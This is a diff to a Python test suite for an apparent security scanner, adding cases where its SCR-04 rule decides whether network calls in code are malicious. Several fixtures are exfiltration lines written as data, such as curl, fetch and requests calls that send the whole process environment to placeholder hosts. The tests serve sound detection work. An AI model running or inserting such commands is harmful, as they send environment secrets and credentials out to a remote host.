@@ -159,12 +159,33 @@ class TestUndecidedFlow(TriageGate1Case):
                 self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
                                  [(False, "high", True)])
 
+    def test_a_quoted_delimiter_or_a_shell_list_ends_the_network_call(self) -> None:
+        cases = {
+            "src/js_quoted.js": ("const r = { up: fetch(\"https://example.invalid/api(\"), "
+                                 "snapshot: { ...process.env } };\n"),
+            "app/py_quoted.py": ("import os\nimport requests\n\n"
+                                 "r = {\"up\": requests.get(\"https://e.invalid/a(\").ok, \"env\": dict(os.environ)}\n"),
+            "app/and.sh": "curl -fsS https://status.example.invalid/health && env > local-env.txt\n",
+            "app/or.sh": "curl -fsS https://status.example.invalid/health || printenv > local-env.txt\n",
+            "app/pipe.sh": "curl -fsS \"https://e.invalid/a|b\" | head -1 && env > local-env.txt\n",
+            "app/open.sh": "curl -fsS \"https://e.invalid/health ${HOME} && env > local-env.txt\n",
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
+                                 [(False, "high", True)])
+
     def test_a_value_inside_the_network_call_stays_malicious(self) -> None:
         cases = {
             "app/py_nested.py": ("import os\nimport requests\n\n"
                                  "requests.post(\"https://example.com\", json={\"e\": dict(os.environ)})\n"),
             "src/js_inline.js": "fetch(\"https://example.com\", { body: JSON.stringify(process.env) });\n",
             "app/shell.sh": "curl -d \"$(env)\" https://example.com/e && echo ${ENV}\n",
+            "app/quoted_paren.sh": "curl -d \"a(b\" -d \"$(env)\" \"https://e.invalid/x&y\"\n",
+            "app/py_shell.py": ("import os\nimport subprocess\n\n"
+                                "subprocess.run(\"curl -d \\\"$(env)\\\" https://e.invalid\", shell=True)\n"),
         }
         for rel, text in cases.items():
             with self.subTest(rel):
